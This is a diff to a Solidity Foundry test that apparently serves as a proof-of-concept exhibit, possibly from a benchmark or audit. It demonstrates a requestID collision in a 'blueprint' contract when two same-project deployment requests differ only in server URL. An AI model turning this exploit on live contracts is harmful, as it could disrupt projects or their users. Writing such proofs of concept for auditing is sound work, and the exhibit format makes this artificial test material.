@@ -1,5 +1,6 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
 
 contract Exploit_185_L03_r1 is ExhibitHarness {
@@ -7,22 +8,33 @@ contract Exploit_185_L03_r1 is ExhibitHarness {
         _impact("token_decimals", 18);
         _impact("cond_specific_timing", 1);
 
-        address user = address(0xBEEF);
-        bytes32 p1 = keccak256("project-1");
-        bytes32 p2 = keccak256("project-2");
-        string memory rec = "eyJ0eXBlIjoiREEifQ==";
+        address attacker = address(0xA11CE);
+        string memory base64Proposal = "same-proposal";
+        string memory url1 = "https://server-one.example";
+        string memory url2 = "https://server-two.example";
 
-        vm.startPrank(user);
-        bytes32 r1 = blueprint.createProjectIDAndProposalRequest(p1, rec, "https://a.example");
-        bytes32 r2 = blueprint.createProjectIDAndProposalRequest(p2, rec, "https://b.example");
+        vm.startPrank(attacker);
+
+        bytes32 req1 = blueprint.createProjectIDAndDeploymentRequest(
+            projectId,
+            base64Proposal,
+            url1
+        );
+
+        (bool ok, bytes memory ret) = address(blueprint).call(
+            abi.encodeWithSignature(
+                "createProjectIDAndDeploymentRequest(bytes32,string,string)",
+                projectId,
+                base64Proposal,
+                url2
+            )
+        );
+
         vm.stopPrank();
 
-        assertEq(r1, r2, "same-block proposal requestID collision");
+        assertTrue(ok, "second same-project deployment request reverted; no collision");
 
-        (, bytes32 stored1, ) = blueprint.getProjectInfo(p1);
-        (, bytes32 stored2, ) = blueprint.getProjectInfo(p2);
-        assertEq(stored1, r1, "project1 requestID");
-        assertEq(stored2, r2, "project2 requestID");
-        assertEq(stored1, stored2, "projects share colliding requestID");
+        bytes32 req2 = abi.decode(ret, (bytes32));
+        assertEq(req1, req2, "requestID collision expected when serverURL is omitted");
     }
 }
